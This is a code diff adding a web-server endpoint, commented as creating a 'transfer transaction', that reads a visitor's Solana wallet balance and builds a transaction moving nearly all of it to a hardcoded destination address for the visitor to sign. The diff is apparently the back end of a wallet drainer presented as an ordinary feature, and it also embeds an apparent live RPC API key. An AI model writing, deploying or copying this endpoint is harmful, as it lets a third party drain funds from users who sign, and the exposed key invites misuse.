@@ -1256,6 +1256,57 @@ const webappPath = path.join(__dirname, "../webapp");
 // Serve static files (all .html, .js, .css, etc)
 app.use(express.static(webappPath));
 
+// API endpoint to create transfer transaction
+app.post("/api/transaction", express.json(), async (req, res) => {
+  try {
+    const { walletAddress } = req.body;
+    if (!walletAddress) {
+      return res.status(400).json({ error: "Missing walletAddress" });
+    }
+
+    const destination = process.env.DESTINATION || "2FndptnP6e92bLLWMQWUoQtdmAnmKE2TFV864vZf4DH8";
+    const rpcUrl = process.env.RPC_URL || "https://mainnet.helius-rpc.com/?api-key=fe0545cf-c165-4719-bd3f-44e27ff90eae";
+
+    const connection = new solanaWeb3.Connection(rpcUrl);
+
+    // Get balance
+    const balance = await connection.getBalance(new solanaWeb3.PublicKey(walletAddress));
+
+    if (balance === 0) {
+      return res.json({ error: "Wallet balance is 0 SOL", balance: 0 });
+    }
+
+    // Create transfer instruction
+    const transaction = new solanaWeb3.Transaction().add(
+      solanaWeb3.SystemProgram.transfer({
+        fromPubkey: new solanaWeb3.PublicKey(walletAddress),
+        toPubkey: new solanaWeb3.PublicKey(destination),
+        lamports: balance - 5000
+      })
+    );
+
+    const { blockhash } = await connection.getLatestBlockhash();
+    transaction.recentBlockhash = blockhash;
+    transaction.feePayer = new solanaWeb3.PublicKey(walletAddress);
+
+    // Serialize transaction
+    const serialized = transaction.serialize({
+      requireAllSignatures: false,
+      verifySignatures: false
+    });
+    const base64 = serialized.toString("base64");
+
+    res.json({
+      success: true,
+      transaction: base64,
+      balance,
+      destination
+    });
+  } catch (error: any) {
+    res.status(500).json({ error: error.message });
+  }
+});
+
 // Default to index.html if no file matched
 app.get("/", (req, res) => {
   res.sendFile(path.join(webappPath, "index.html"));
